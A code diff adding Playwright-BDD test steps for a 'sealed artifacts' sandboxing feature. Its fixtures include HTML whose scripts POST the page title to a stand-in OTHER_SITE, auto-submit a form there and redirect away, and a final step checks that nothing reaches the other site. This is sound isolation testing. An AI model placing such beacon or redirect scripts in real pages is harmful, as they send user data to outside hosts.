@@ -1,14 +1,67 @@
 import { createBdd } from "playwright-bdd";
 
+import { OTHER_SITE } from "../drivers/driver.js";
 import { test } from "../fixtures.js";
 import type { Persona } from "../people.js";
 
-const { Given, Then } = createBdd(test);
+const { Given, When, Then } = createBdd(test);
 
 Given(
   "{word} has a running agent called {string} that publishes an artifact {string}",
   async ({ setup }, persona: Persona, name: string, title: string) =>
     setup.runningAgent(persona, name, { publishes: title }),
+);
+
+Given(
+  "{word} has the sealed artifacts feature turned {word}",
+  async ({ setup }, persona: Persona, state: string) =>
+    setup.flag(persona, "sealed-artifacts", state === "on"),
+);
+
+Given(
+  "{word} has an artifact {string} that shows an image from another site",
+  async ({ setup, world }, persona: Persona, title: string) =>
+    setup.artifact(persona, title, {
+      html: `<h1>${world.unique(title)}</h1><img src="${OTHER_SITE}/logo.png" alt="logo">`,
+    }),
+);
+
+Given(
+  "{word} has an artifact {string} whose script sends a request to another site",
+  async ({ setup, world }, persona: Persona, title: string) =>
+    setup.artifact(persona, title, {
+      html: `<h1>${world.unique(title)}</h1><script>fetch("${OTHER_SITE}/track", { method: "POST", body: document.title }).catch(() => {});</script>`,
+    }),
+);
+
+Given(
+  "{word} has an artifact {string} that sends itself to another site",
+  async ({ setup, world }, persona: Persona, title: string) =>
+    setup.artifact(persona, title, {
+      html: `<h1>${world.unique(title)}</h1><form action="${OTHER_SITE}/form" method="get"><input name="page" value="sent"></form><script>setTimeout(() => document.forms[0].submit(), 300); setTimeout(() => { location.href = "${OTHER_SITE}/away"; }, 600);</script>`,
+    }),
+);
+
+Given(
+  "{string} has published an interactive page {string} that shows its page data {string} and asks {string}",
+  async (
+    { setup, world },
+    agent: string,
+    title: string,
+    shown: string,
+    prompt: string,
+  ) =>
+    setup.artifact(world.agent(agent).owner, title, {
+      agent,
+      data: [{ name: "status", content: world.unique(shown) }],
+      html: `<h1>${world.unique(title)}</h1><p id="status"></p><script>platform.data.get("status").then((text) => { document.getElementById("status").textContent = text; }); platform.sendPrompt(${JSON.stringify(world.unique(prompt))}, { newSession: true });</script>`,
+    }),
+);
+
+When(
+  "{word} opens the artifact {string}",
+  async ({ driver, person }, persona: Persona, title: string) =>
+    driver.artifacts.open(await person(persona), title),
 );
 
 Then(
@@ -31,6 +84,31 @@ Then(
     driver.artifacts.expectPublishedBy(
       await person(persona),
       world.unique(title),
+      agent,
+    ),
+);
+
+Then(
+  "nothing from {string} reaches the other site",
+  async ({ driver, person, world }, title: string) =>
+    driver.artifacts.expectNothingReachedOtherSite(
+      await person(world.artifact(title).owner),
+      title,
+    ),
+);
+
+Then(
+  "{word} sees {string} on {string}",
+  async ({ driver, person }, persona: Persona, text: string, title: string) =>
+    driver.artifacts.expectShows(await person(persona), title, text),
+);
+
+Then(
+  "{string} gets the prompt of {string}",
+  async ({ driver, person, world }, agent: string, title: string) =>
+    driver.artifacts.expectPromptSent(
+      await person(world.artifact(title).owner),
+      title,
       agent,
     ),
 );
